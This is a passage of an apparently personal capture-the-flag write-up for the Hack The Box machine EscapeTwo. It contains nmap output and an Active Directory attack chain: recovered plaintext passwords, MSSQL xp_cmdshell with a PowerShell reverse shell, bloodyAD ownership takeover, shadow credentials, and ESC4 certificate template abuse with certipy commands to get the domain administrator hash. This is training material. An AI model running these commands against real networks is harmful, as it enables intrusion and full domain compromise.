+<span class="line"><span>| Issuer: commonName=SSL_Self_Signed_Fallback</span></span>
+<span class="line"><span>| Public Key type: rsa</span></span>
+<span class="line"><span>| Public Key bits: 2048</span></span>
+<span class="line"><span>| Signature Algorithm: sha256WithRSAEncryption</span></span>
+<span class="line"><span>| Not valid before: 2026-12-18T10:24:46</span></span>
+<span class="line"><span>| Not valid after:  2056-12-18T10:24:46</span></span>
+<span class="line"><span>| MD5:     3928 e582 8b04 e61f ac72 0bf6 8b21 e2a1</span></span>
+<span class="line"><span>| SHA-1:   f248 e276 b343 2861 1e2e 21f4 febd 1a3f 4852 1afe</span></span>
+<span class="line"><span>| SHA-256: 6619 2a9b fa3b 76a2 32e5 9b0c 7490 ee49 caed c8a1 678a f1d3 4d2f c1aa 0998 1fc3</span></span>
+<span class="line"><span>| -----BEGIN CERTIFICATE-----</span></span>
+<span class="line"><span>| &lt;snip&gt;</span></span>
+<span class="line"><span>|_-----END CERTIFICATE-----</span></span>
+<span class="line"><span>3268/tcp  open  ldap              syn-ack ttl 127 Microsoft Windows Active Directory LDAP (Domain: sequel.htb, Site: Default-First-Site-Name)</span></span>
+<span class="line"><span>| ssl-cert: Subject: </span></span>
+<span class="line"><span>| Subject Alternative Name: DNS:DC01.sequel.htb, DNS:sequel.htb, DNS:SEQUEL</span></span>
+<span class="line"><span>| Issuer: commonName=sequel-DC01-CA/domainComponent=sequel</span></span>
+<span class="line"><span>| Public Key type: rsa</span></span>
+<span class="line"><span>| Public Key bits: 2048</span></span>
+<span class="line"><span>| Signature Algorithm: sha256WithRSAEncryption</span></span>
+<span class="line"><span>| Not valid before: 2025-06-26T11:46:45</span></span>
+<span class="line"><span>| Not valid after:  2124-06-08T17:00:40</span></span>
+<span class="line"><span>| MD5:     b55a a63f 50ba ed44 f865 820a 5b8e f493</span></span>
+<span class="line"><span>| SHA-1:   a87b 9555 5164 74d3 f73f bded 72e7 baab db76 c12a</span></span>
+<span class="line"><span>| SHA-256: cf83 b653 43df 3ffb 1a19 69c8 300f daec 9b9c 3b17 66b1 3f48 a14d c0ac 4e7c 0cdb</span></span>
+<span class="line"><span>| -----BEGIN CERTIFICATE-----</span></span>
+<span class="line"><span>&lt;snip&gt;</span></span>
+<span class="line"><span>|_-----END CERTIFICATE-----</span></span>
+<span class="line"><span>|_ssl-date: 2026-12-18T10:32:01+00:00; -1m48s from scanner time.</span></span>
+<span class="line"><span>3269/tcp  open  globalcatLDAPssl? syn-ack ttl 127</span></span>
+<span class="line"><span>|_ssl-date: 2026-12-18T10:32:01+00:00; -1m48s from scanner time.</span></span>
+<span class="line"><span>| ssl-cert: Subject: </span></span>
+<span class="line"><span>| Subject Alternative Name: DNS:DC01.sequel.htb, DNS:sequel.htb, DNS:SEQUEL</span></span>
+<span class="line"><span>| Issuer: commonName=sequel-DC01-CA/domainComponent=sequel</span></span>
+<span class="line"><span>| Public Key type: rsa</span></span>
+<span class="line"><span>| Public Key bits: 2048</span></span>
+<span class="line"><span>| Signature Algorithm: sha256WithRSAEncryption</span></span>
+<span class="line"><span>| Not valid before: 2025-06-26T11:46:45</span></span>
+<span class="line"><span>| Not valid after:  2124-06-08T17:00:40</span></span>
+<span class="line"><span>| MD5:     b55a a63f 50ba ed44 f865 820a 5b8e f493</span></span>
+<span class="line"><span>| SHA-1:   a87b 9555 5164 74d3 f73f bded 72e7 baab db76 c12a</span></span>
+<span class="line"><span>| SHA-256: cf83 b653 43df 3ffb 1a19 69c8 300f daec 9b9c 3b17 66b1 3f48 a14d c0ac 4e7c 0cdb</span></span>
+<span class="line"><span>| -----BEGIN CERTIFICATE-----</span></span>
+<span class="line"><span>&lt;snip&gt;</span></span>
+<span class="line"><span>|_-----END CERTIFICATE-----</span></span>
+<span class="line"><span>5985/tcp  open  http              syn-ack ttl 127 Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)</span></span>
+<span class="line"><span>|_http-server-header: Microsoft-HTTPAPI/2.0</span></span>
+<span class="line"><span>|_http-title: Not Found</span></span>
+<span class="line"><span>9389/tcp  open  mc-nmf            syn-ack ttl 127 .NET Message Framing</span></span>
+<span class="line"><span>47001/tcp open  http              syn-ack ttl 127 Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)</span></span>
+<span class="line"><span>|_http-title: Not Found</span></span>
+<span class="line"><span>|_http-server-header: Microsoft-HTTPAPI/2.0</span></span>
+<span class="line"><span>49664/tcp open  unknown           syn-ack ttl 127</span></span>
+<span class="line"><span>49665/tcp open  unknown           syn-ack ttl 127</span></span>
+<span class="line"><span>49666/tcp open  unknown           syn-ack ttl 127</span></span>
+<span class="line"><span>49667/tcp open  unknown           syn-ack ttl 127</span></span>
+<span class="line"><span>49691/tcp open  ncacn_http        syn-ack ttl 127 Microsoft Windows RPC over HTTP 1.0</span></span>
+<span class="line"><span>49692/tcp open  unknown           syn-ack ttl 127</span></span>
+<span class="line"><span>49693/tcp open  unknown           syn-ack ttl 127</span></span>
+<span class="line"><span>49714/tcp open  unknown           syn-ack ttl 127</span></span>
+<span class="line"><span>49728/tcp open  unknown           syn-ack ttl 127</span></span>
+<span class="line"><span>49738/tcp open  unknown           syn-ack ttl 127</span></span>
+<span class="line"><span>1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :</span></span>
+<span class="line"><span>SF-Port139-TCP:V=7.991%I=7%D=12/18%Time=6B250B6A%P=x86_64-pc-linux-gnu%r(G</span></span>
+<span class="line"><span>SF:etRequest,5,"\x83\0\0\x01\x8f");</span></span>
+<span class="line"><span>Service Info: Host: DC01; OS: Windows; CPE: cpe:/o:microsoft:windows</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>Host script results:</span></span>
+<span class="line"><span>| p2p-conficker: </span></span>
+<span class="line"><span>|   Checking for Conficker.C or higher...</span></span>
+<span class="line"><span>|   Check 1 (port 55945/tcp): CLEAN (Couldn't establish connection (TIMEOUT))</span></span>
+<span class="line"><span>|   Check 2 (port 35021/tcp): CLEAN (Couldn't establish connection (TIMEOUT))</span></span>
+<span class="line"><span>|   Check 3 (port 30386/udp): CLEAN (Couldn't receive bytes: TIMEOUT)</span></span>
+<span class="line"><span>|   Check 4 (port 30123/udp): CLEAN (Couldn't receive bytes: TIMEOUT)</span></span>
+<span class="line"><span>|_  0/4 checks are positive: Host is CLEAN or ports are blocked</span></span>
+<span class="line"><span>| smb2-time: </span></span>
+<span class="line"><span>|   date: 2026-12-18T10:29:32</span></span>
+<span class="line"><span>|_  start_date: N/A</span></span>
+<span class="line"><span>|_clock-skew: mean: -1m48s, deviation: 0s, median: -1m48s</span></span>
+<span class="line"><span>| smb2-security-mode: </span></span>
+<span class="line"><span>|   3.1.1: </span></span>
+<span class="line"><span>|_    Message signing enabled and required</span></span></code></pre>
+<p>the nmap output shows quite a few ports open: SMB on 445, LDAP on 389, and kerberos on 88, which points to Active Directory. there’s also Microsoft SQL Server listening on 1433. from the output i get the domain name sequel.htb and the domain controller dc01.sequel.htb, which i add to my /etc/hosts file</p>
+<p>i enumerated the shares present using the provided creds, <code>rose</code>:<code>KxEPkKe6R8su</code></p>
+<p><img loading="lazy" width="1894" height="514" src="/media/articles/escapetwo/dddbfc0c37a3f9a06152d95c074ae832.png" alt="The SMB share table shows read access to Accounting Department, IPC$, NETLOGON, SYSVOL and Users."></p>
+<p>i have read access to the Accounting Department share</p>
+<p><img loading="lazy" width="979" height="331" src="/media/articles/escapetwo/56b814128dd16e0b7075344d812325ad.png" alt="The Accounting Department share contains accounting_2024.xlsx and accounts.xlsx."></p>
+<p>in there are two xlsx files, <code>accounting_2024.xlsx</code> and <code>accounts.xlsx</code></p>
+<p><img loading="lazy" width="1797" height="186" src="/media/articles/escapetwo/ae8047f479affedadd004d6782c669aa.png" alt="The file utility identifies accounts.xlsx as ZIP archive data."></p>
+<p>both files are corrupt. to fix that i need to check the magic number of the file, Wikipedia has a <a href="https://en.wikipedia.org/wiki/List_of_file_signatures">List of File Signatures</a> page that has an entry that includes <code>.xlsx</code>:</p>
+<p><img loading="lazy" width="956" height="528" src="/media/articles/escapetwo/e6c3dd2bdb1ef2f76313424704fc5dd1.png" alt="A file signature table highlights XLSX among formats that use ZIP headers."></p>
+<p><img loading="lazy" width="819" height="597" src="/media/articles/escapetwo/7a98d12f2cc1d65488aebb36bce4fbbc.png" alt="The accounts.xlsx hex view begins with the ZIP signature and shows workbook.xml references."></p>
+<p>both of their headers were different from the correct one, fixing the bytes gets the spreadsheet readable again</p>
+<p><img loading="lazy" width="506" height="119" src="/media/articles/escapetwo/2676d7d337a2a17e14fd58d8155929a1.png" alt="The spreadsheet lists names, email addresses, usernames and plaintext passwords for four accounts."></p>
+<p>there were passwords for a few users in the spreadsheet, looks like mssql users and passwords:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>angela:0fwz7Q4mSpurIt99</span></span>
+<span class="line"><span>oscar:86LxLBMgEWaKUnBG</span></span>
+<span class="line"><span>kevin:Md9Wlq1E5bZnVDVo</span></span>
+<span class="line"><span>sa:MSSQLP@ssw0rd!</span></span></code></pre>
+<p>next i tried authenticating to mssql, needed to use <code>--local-auth</code> since these are SQL logins rather than domain accounts:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>netexec mssql DC01.sequel.htb -u sa -p 'MSSQLP@ssw0rd!' --local-auth</span></span></code></pre>
+<p>the sa login worked</p>
+<p><img loading="lazy" width="1895" height="386" src="/media/articles/escapetwo/2505e19c087bc953508a85027bb10c2f.png" alt="Two SQL Server login results show an untrusted domain error followed by a successful local login."></p>
+<h4 id="shell-as-sa">Shell As sa</h4>
+<p>using impacket:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>impacket-mssqlclient 'sa:MSSQLP@ssw0rd!@dc01.sequel.htb' </span></span></code></pre>
+<p>logged in fine</p>
+<p><img loading="lazy" width="1332" height="439" src="/media/articles/escapetwo/98ed62b5f356123ff50f6f9f39921dc7.png" alt="The SQL client reports Microsoft SQL Server 2019 and opens a prompt in the master database."></p>
+<p>created a powershell command i can execute through <a href="https://www.revshells.com/">revshells</a>, using the PowerShell #3 (Base64) payload</p>
+<p><img loading="lazy" width="1464" height="921" src="/media/articles/escapetwo/5d79577f5837389062b5780f061ccf9e.png" alt="A Windows shell generator displays listener settings and a selected Base64 PowerShell option."></p>
+<p>running the reverse shell through sql got blocked by defender, so re-enabling xp_cmdshell first got it working</p>
+<p><img loading="lazy" width="1911" height="714" src="/media/articles/escapetwo/3a67f429aea36ff591fa0a70dfbe478b.png" alt="SQL Server initially blocks xp_cmdshell, then reports a configuration change from disabled to enabled."></p>
+<h2 id="initial-foothold">Initial Foothold</h2>
+<p>got a shell on my <code>rlwrap</code> listener</p>
+<p><img loading="lazy" width="803" height="196" src="/media/articles/escapetwo/9a6354c60de841fdb047b322c8e25654.png" alt="A terminal receives a connection and identifies the PowerShell session as the SQL service account."></p>
+<p>i ran <code>tree /f /a</code> at <code>c:\</code></p>
+<p><img loading="lazy" width="420" height="480" src="/media/articles/escapetwo/ee8b9f3cc069c161081f58b5bffcde85.webp" alt="A man in a red shirt raises his hands to his temples as the word NO flashes across the GIF."></p>
+<p>don’t do that, had to wait a while for it to finish</p>
+<p>there’s an SQL2019 folder which looks interesting to look at</p>
+<p><img loading="lazy" width="890" height="399" src="/media/articles/escapetwo/64fb3fcde8220d5e8ff62467e017e4d9.png" alt="The Windows system drive listing includes SQL2019 alongside Users and Program Files."></p>
+<p>found <code>sql-Configuration.INI</code> in the dir, which has <code>SQLSVCPASSWORD="******"</code> and also <code>SAPWD="MSSQLP@ssw0rd!"</code>, which is the sa password. worth checking if any other user reuses one of those two passwords</p>
+<p><img loading="lazy" width="836" height="952" src="/media/articles/escapetwo/706063400d5932b87971a88bf16e6927.png" alt="The SQL Server installation configuration highlights plaintext service account and database administrator passwords."></p>
+<p>looking at the Users directory, there’s one other user, <code>ryan</code>, other than <code>sql_svc</code></p>
+<p><img loading="lazy" width="682" height="334" src="/media/articles/escapetwo/8582cace36c33c92ffa6adb29af77a8f.png" alt="The Users directory lists Administrator, Public, ryan and sql_svc."></p>
+<p>tried both of those passwords against ryan to see if either one worked</p>
+<p><img loading="lazy" width="1882" height="174" src="/media/articles/escapetwo/da1b98f2c48b9115b0ade31460a3e3ac.png" alt="The SMB authentication result shows a successful login for Ryan on DC01."></p>
+<p>one of them did, now i can WinRM in as ryan <img loading="lazy" width="1901" height="584" src="/media/articles/escapetwo/1cdc3e1f9ba5330957f91e8018ea6dd8.png" alt="An Evil-WinRM session in Ryan’s Documents folder confirms the current user is Ryan."></p>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<p><img loading="lazy" width="1299" height="435" src="/media/articles/escapetwo/4aa8951e556849a377b87bc2c1ab57de.png" alt="Ryan’s privilege table lists three enabled privileges, including adding workstations to the domain."></p>
+<p>checking groups</p>
+<p><img loading="lazy" width="1916" height="901" src="/media/articles/escapetwo/6e7d755d613a56bcf011cf479d99d7db.png" alt="Ryan’s group memberships include the highlighted Certificate Service DCOM Access group."></p>
+<p>there’s a CA-related group on the machine, so i ran bloodhound to see what i could do to priv esc</p>
+<p><img loading="lazy" width="1565" height="611" src="/media/articles/escapetwo/f526be4ebcbc314e5ecf7ef2978ba158.png" alt="The BloodHound collection summary reports 10 users and 59 groups and lists the resulting ZIP archive."></p>
+<p>ryan has <code>WriteOwner</code> over CA_SVC:</p>
+<p><img loading="lazy" width="932" height="538" src="/media/articles/escapetwo/6fac9b3dfbaff064991f8daefd375aa0.png" alt="BloodHound shows a WriteOwner relationship from Ryan to the CA service account."></p>
+<p>using certipy-ad alone didn’t work, this fails because ryan isn’t currently the owner of ca_svc. bloodhound shows it’s owned by the Domain Admins group:</p>
+<p><img loading="lazy" width="1892" height="397" src="/media/articles/escapetwo/e669005389fc6f8b4dc390345a0635f0.png" alt="Certipy reports insufficient access rights when updating the CA service account’s key credentials."></p>
+<p><img loading="lazy" width="420" height="471" src="/media/articles/escapetwo/4cad78c9bbda90ccf50e67d4e85ff2b8.png" alt="The directory graph highlights the Domain Admins ownership relationship with the CA service account."></p>
+<p>i used <a href="https://github.com/CravateRouge/bloodyAD">BloodyAD</a> to set ryan as the owner, then gave ryan full control:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>bloodyad -d sequel.htb --host 10.129.232.128 -u ryan -p ****** set owner ca_svc ryan </span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>bloodyad -d sequel.htb --host 10.129.232.128 -u ryan -p ****** add genericAll ca_svc ryan</span></span></code></pre>
+<p>both commands went through fine</p>
+<p><img loading="lazy" width="1268" height="194" src="/media/articles/escapetwo/3f81fb9aaeb15e6c55f5db241414a6fb.png" alt="Terminal output confirms a change of account ownership and reports GenericAll access for Ryan."></p>
+<p>now rerunning <code>certipy-ad</code>:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>certipy-ad shadow auto -u ryan@sequel.htb -p ****** -account 'ca_svc' -dc-ip 10.129.232.128</span></span></code></pre>
+<p>got the ca_svc hash this way</p>
+<p><img loading="lazy" width="1899" height="705" src="/media/articles/escapetwo/952510f4d36ffbe6756a1979c8bc7bc7.png" alt="Certipy reports a saved credential cache, an error restoring key credentials and a returned account hash."></p>
+<p>checking if the hash works</p>
+<p><img loading="lazy" width="1899" height="152" src="/media/articles/escapetwo/32d7526ea19b6b30d7be84af72f24bdb.png" alt="The SMB result shows successful authentication to DC01 as the CA service account."></p>
+<p>it works</p>
+<h3 id="adcs-enumeration">ADCS Enumeration</h3>
+<p>i ran <a href="https://github.com/ly4k/Certipy">Certipy</a> as the ca_svc user to look for vulnerable templates:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>certipy-ad find -vulnerable -u ca_svc -hashes 3b181b914e7a9d5508ea1e20bc2b7fce -dc-ip 10.129.232.128 -stdout</span></span></code></pre>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>Certipy v5.0.4 - by Oliver Lyak (ly4k)</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>[*] Finding certificate templates</span></span>
+<span class="line"><span>[*] Found 34 certificate templates</span></span>
+<span class="line"><span>[*] Finding certificate authorities</span></span>
+<span class="line"><span>[*] Found 1 certificate authority</span></span>
+<span class="line"><span>[*] Found 12 enabled certificate templates</span></span>
+<span class="line"><span>[*] Finding issuance policies</span></span>
+<span class="line"><span>[*] Found 15 issuance policies</span></span>
+<span class="line"><span>[*] Found 0 OIDs linked to templates</span></span>
+<span class="line"><span>[*] Retrieving CA configuration for 'sequel-DC01-CA' via RRP</span></span>
+<span class="line"><span>[!] Failed to connect to remote registry. Service should be starting now. Trying again...</span></span>
+<span class="line"><span>[*] Successfully retrieved CA configuration for 'sequel-DC01-CA'</span></span>
+<span class="line"><span>[*] Checking web enrollment for CA 'sequel-DC01-CA' @ 'DC01.sequel.htb'</span></span>
+<span class="line"><span>[!] Error checking web enrollment: timed out</span></span>
+<span class="line"><span>[!] Use -debug to print a stacktrace</span></span>
+<span class="line"><span>[!] Error checking web enrollment: timed out</span></span>
+<span class="line"><span>[!] Use -debug to print a stacktrace</span></span>
+<span class="line"><span>[*] Enumeration output:</span></span>
+<span class="line"><span>Certificate Authorities</span></span>
+<span class="line"><span>  0</span></span>
+<span class="line"><span>    CA Name                             : sequel-DC01-CA</span></span>
+<span class="line"><span>    DNS Name                            : DC01.sequel.htb</span></span>
+<span class="line"><span>    Certificate Subject                 : CN=sequel-DC01-CA, DC=sequel, DC=htb</span></span>
+<span class="line"><span>    Certificate Serial Number           : 152DBD2D8E9C079742C0F3BFF2A211D3</span></span>
+<span class="line"><span>    Certificate Validity Start          : 2024-06-08 16:50:40+00:00</span></span>
+<span class="line"><span>    Certificate Validity End            : 2124-06-08 17:00:40+00:00</span></span>
+<span class="line"><span>    Web Enrollment</span></span>
+<span class="line"><span>      HTTP</span></span>
+<span class="line"><span>        Enabled                         : False</span></span>
+<span class="line"><span>      HTTPS</span></span>
+<span class="line"><span>        Enabled                         : False</span></span>
+<span class="line"><span>    User Specified SAN                  : Disabled</span></span>
+<span class="line"><span>    Request Disposition                 : Issue</span></span>
+<span class="line"><span>    Enforce Encryption for Requests     : Enabled</span></span>
+<span class="line"><span>    Active Policy                       : CertificateAuthority_MicrosoftDefault.Policy</span></span>
+<span class="line"><span>    Permissions</span></span>
+<span class="line"><span>      Owner                             : SEQUEL.HTB\Administrators</span></span>
+<span class="line"><span>      Access Rights</span></span>
+<span class="line"><span>        ManageCa                        : SEQUEL.HTB\Administrators</span></span>
+<span class="line"><span>                                          SEQUEL.HTB\Domain Admins</span></span>
+<span class="line"><span>                                          SEQUEL.HTB\Enterprise Admins</span></span>
+<span class="line"><span>        ManageCertificates              : SEQUEL.HTB\Administrators</span></span>
+<span class="line"><span>                                          SEQUEL.HTB\Domain Admins</span></span>
+<span class="line"><span>                                          SEQUEL.HTB\Enterprise Admins</span></span>
+<span class="line"><span>        Enroll                          : SEQUEL.HTB\Authenticated Users</span></span>
+<span class="line"><span>Certificate Templates</span></span>
+<span class="line"><span>  0</span></span>
+<span class="line"><span>    Template Name                       : DunderMifflinAuthentication</span></span>
+<span class="line"><span>    Display Name                        : Dunder Mifflin Authentication</span></span>
+<span class="line"><span>    Certificate Authorities             : sequel-DC01-CA</span></span>
+<span class="line"><span>    Enabled                             : True</span></span>
+<span class="line"><span>    Client Authentication               : True</span></span>
+<span class="line"><span>    Enrollment Agent                    : False</span></span>
+<span class="line"><span>    Any Purpose                         : False</span></span>
+<span class="line"><span>    Enrollee Supplies Subject           : False</span></span>
+<span class="line"><span>    Certificate Name Flag               : SubjectAltRequireDns</span></span>
+<span class="line"><span>                                          SubjectRequireCommonName</span></span>
+<span class="line"><span>    Enrollment Flag                     : PublishToDs</span></span>
+<span class="line"><span>                                          AutoEnrollment</span></span>
+<span class="line"><span>    Extended Key Usage                  : Client Authentication</span></span>
+<span class="line"><span>                                          Server Authentication</span></span>
+<span class="line"><span>    Requires Manager Approval           : False</span></span>
+<span class="line"><span>    Requires Key Archival               : False</span></span>
+<span class="line"><span>    Authorized Signatures Required      : 0</span></span>
+<span class="line"><span>    Schema Version                      : 2</span></span>
+<span class="line"><span>    Validity Period                     : 1000 years</span></span>
+<span class="line"><span>    Renewal Period                      : 6 weeks</span></span>
+<span class="line"><span>    Minimum RSA Key Length              : 2048</span></span>
+<span class="line"><span>    Template Created                    : 2026-12-18T13:19:27+00:00</span></span>
+<span class="line"><span>    Template Last Modified              : 2026-12-18T13:19:27+00:00</span></span>
+<span class="line"><span>    Permissions</span></span>
+<span class="line"><span>      Enrollment Permissions</span></span>
+<span class="line"><span>        Enrollment Rights               : SEQUEL.HTB\Domain Admins</span></span>
+<span class="line"><span>                                          SEQUEL.HTB\Enterprise Admins</span></span>
+<span class="line"><span>      Object Control Permissions</span></span>
+<span class="line"><span>        Owner                           : SEQUEL.HTB\Enterprise Admins</span></span>
+<span class="line"><span>        Full Control Principals         : SEQUEL.HTB\Domain Admins</span></span>
+<span class="line"><span>                                          SEQUEL.HTB\Enterprise Admins</span></span>
+<span class="line"><span>                                          SEQUEL.HTB\Cert Publishers</span></span>
+<span class="line"><span>        Write Owner Principals          : SEQUEL.HTB\Domain Admins</span></span>
+<span class="line"><span>                                          SEQUEL.HTB\Enterprise Admins</span></span>
+<span class="line"><span>                                          SEQUEL.HTB\Cert Publishers</span></span>
+<span class="line"><span>        Write Dacl Principals           : SEQUEL.HTB\Domain Admins</span></span>
+<span class="line"><span>                                          SEQUEL.HTB\Enterprise Admins</span></span>
+<span class="line"><span>                                          SEQUEL.HTB\Cert Publishers</span></span>
+<span class="line"><span>        Write Property Enroll           : SEQUEL.HTB\Domain Admins</span></span>
+<span class="line"><span>                                          SEQUEL.HTB\Enterprise Admins</span></span>
+<span class="line"><span>    [+] User Enrollable Principals      : SEQUEL.HTB\Cert Publishers</span></span>
+<span class="line"><span>    [+] User ACL Principals             : SEQUEL.HTB\Cert Publishers</span></span>
+<span class="line"><span>    [!] Vulnerabilities</span></span>
+<span class="line"><span>      ESC4                              : User has dangerous permissions.</span></span></code></pre>
+<p>the template <code>DunderMifflinAuthentication</code> is vulnerable, since the <code>Cert Publishers group</code> has dangerous permissions. starting by modifying the certificate template to make it exploitable by <code>ca_svc</code>. used the certipy template command to update the template configuration while saving a backup of the original settings:</p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>certipy-ad template -u ca_svc@sequel.htb -hashes 3b181b914e7a9d5508ea1e20bc2b7fce -dc-ip 10.129.81.16 -target dc01.sequel.htb -template DunderMifflinAuthentication -debug</span></span></code></pre>
+<p><img loading="lazy" width="1873" height="306" src="/media/articles/escapetwo/eed16fc52d70308fa3de2a8098cf8549.png" alt="Certipy debug output lists the target server, domain and service account for a certificate template query."></p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>certipy-ad template -u ca_svc@sequel.htb -hashes 3b181b914e7a9d5508ea1e20bc2b7fce -dc-ip 10.129.81.16 -target dc01.sequel.htb -template DunderMifflinAuthentication -write-default-configuration -no-save</span></span></code></pre>
+<p>the template config got rewritten</p>
+<p><img loading="lazy" width="1892" height="567" src="/media/articles/escapetwo/2a6971448738312dde0b601ed6be4630.png" alt="The terminal lists certificate template changes and confirms that DunderMifflinAuthentication was updated."></p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>certipy-ad req -u ca_svc@sequel.htb -hashes 3b181b914e7a9d5508ea1e20bc2b7fce -ca sequel-DC01-CA -dc-ip 10.129.81.16 -template DunderMifflinAuthentication -upn administrator@sequel.htb</span></span></code></pre>
+<p>this requested and saved the certificate for the administrator UPN</p>
+<p><img loading="lazy" width="1904" height="358" src="/media/articles/escapetwo/ef5ae4d6c945cd26f2fa0d87e7526c3e.png" alt="The certificate request succeeds and Certipy reports saving the administrator certificate and private key."></p>
+<pre class="astro-code github-dark" style="background-color:#24292e;color:#e1e4e8; overflow-x: auto;" tabindex="0" data-language="plaintext"><code><span class="line"><span>certipy-ad auth -pfx administrator.pfx -dc-ip 10.129.81.16</span></span></code></pre>
+<p>got the administrator’s NT hash back</p>
+<p><img loading="lazy" width="1359" height="403" src="/media/articles/escapetwo/0339a6516f5826de6db4d60807dbfda7.png" alt="The authentication results show an administrator ticket, a saved credential cache and an account hash."></p>
+<p>now i can winRM in as Administrator</p>
+<p><img loading="lazy" width="1335" height="327" src="/media/articles/escapetwo/a20e04729a203337bc4594c7fc9c04c7.png" alt="The final PowerShell session identifies the signed-in user as the domain administrator."></p>
+<p>the troubleshooting notes below are formatted the same way as above, since i hit a few snags getting the certipy commands right</p>
+<h4 id="issue-with--save-old">Issue with <code>-save-old</code></h4>
+<p>problem: i was using <code>-save-old</code>, a flag that existed in older Certipy (v4.8.2) but was removed/renamed in v5.0.4. when certipy-ad hit that invalid argument combination in certain calls, or hit the newer version’s different modification flow, it either threw a usage error (the <code>-save-old</code> case) or, more confusingly, silently did nothing at all (the bare <code>template</code> command with no error and no confirmation prompt shown, likely because v5.0.4 wants <code>-write-default-configuration</code> to actually know what to change, and without it there was nothing to apply).</p>
+<h4 id="domain-not-specified">Domain Not Specified</h4>
+<p>problem: the <code>template</code> command needs the domain explicitly, but <code>-domain</code> isn’t a valid flag in v5.0.4. had to bake it into the username as <code>ca_svc@sequel.htb</code> instead. without it, debug output kept showing <code>Domain: ''</code> and the command would just exit with zero output, no error, no confirmation prompt, nothing — because internally it had no domain to bind to.</p>
+<h4 id="why-req-worked-but-template-didnt">Why <code>req</code> Worked But <code>template</code> Didn’t</h4>
+<p>problem: <code>req</code> had already been fixed earlier with the <code>user@domain</code> syntax, but that fix hadn’t carried over to the <code>template</code> calls yet, since they’re separate subcommands with their own argument parsing. so <code>find</code> (which auto-discovers domain from LDAP) worked fine, but <code>template</code> kept failing silently until the same <code>@domain</code> fix was applied to it too.</p>
+<h4 id="certipy-esc4-troubleshooting-summary">Certipy ESC4 Troubleshooting Summary</h4>
+<ol>
+<li><code>-save-old</code> flag doesn’t exist anymore in Certipy v5.0.4. that was old syntax from v4.8.2, that’s why it threw an error.</li>
+<li>the new way is <code>-write-default-configuration</code> + <code>-no-save</code> to make the template vulnerable like ESC1.</li>
+<li>the <code>template</code> command needs the domain, but there’s no <code>-domain</code> flag. have to put the domain in the username itself, like <code>ca_svc@sequel.htb</code>. otherwise debug shows <code>Domain: ''</code> and the command just does nothing silently.</li>
+<li><code>find</code> auto-detects domain from LDAP, but <code>template</code> doesn’t, have to specify it manually every time.</li>
+<li>correct order: modify the template first (<code>-write-default-configuration -no-save</code>) → request the cert with <code>req</code> (<code>-upn administrator@domain</code>) → get the NT hash with <code>auth</code> → login with <code>evil-winrm</code> using that hash.</li>
+</ol>
+<p>Reference: Certipy GitHub wiki, ESC4 page: <a href="https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation">https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation</a></p>
+<p>The full wiki home with every section (Usage, Command Reference, Authentication etc) is here: <a href="https://github.com/ly4k/Certipy/wiki">https://github.com/ly4k/Certipy/wiki</a></p>
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ul>
+<li>corrupted xlsx files can sometimes just have the wrong magic bytes/zip header, checking a file signatures list and patching the header bytes back can make them readable again</li>
+<li>mssql has local vs Windows auth, <code>--local-auth</code> is needed when authenticating with SQL logins instead of domain accounts</li>
+<li>SQL server install/config files (like <code>sql-Configuration.INI</code>) and error logs can leak service account and sa passwords in cleartext, worth digging through once you land a shell</li>
+<li>password reuse is common, any cracked or found creds are worth trying against other local accounts on the box</li>
+<li><code>WriteOwner</code> on an object doesn’t help directly if you’re not already the owner, tools like BloodyAD can take ownership and grant yourself rights before certipy-ad can act on it</li>
+<li>ESC4 (dangerous template permissions) lets a low-priv account reconfigure a certificate template to make it ESC1-exploitable, then request a cert for a domain admin UPN</li>
+<li>certipy-ad’s CLI changed between v4.8.2 and v5.0.4, the <code>template</code> subcommand now needs the domain baked into <code>user@domain</code> and uses <code>-write-default-configuration -no-save</code> instead of the old <code>-save-old</code> flag</li>
+</ul>
+</div></article><aside class="toc-desktop" data-pagefind-ignore><div class="toc-sticky"><p><!-- @license lucide-static v1.87.0 - ISC -->
+<svg
+  class="lucide lucide-list"
+  xmlns="http://www.w3.org/2000/svg"
+  width="24"
+  height="24"
+  viewBox="0 0 24 24"
+  fill="none"
+  stroke="currentColor"
+  stroke-width="2"
+  stroke-linecap="round"
+  stroke-linejoin="round"
+>
+  <path d="M3 5h.01" />
+  <path d="M3 12h.01" />
+  <path d="M3 19h.01" />
+  <path d="M8 5h13" />
+  <path d="M8 12h13" />
+  <path d="M8 19h13" />
+</svg>
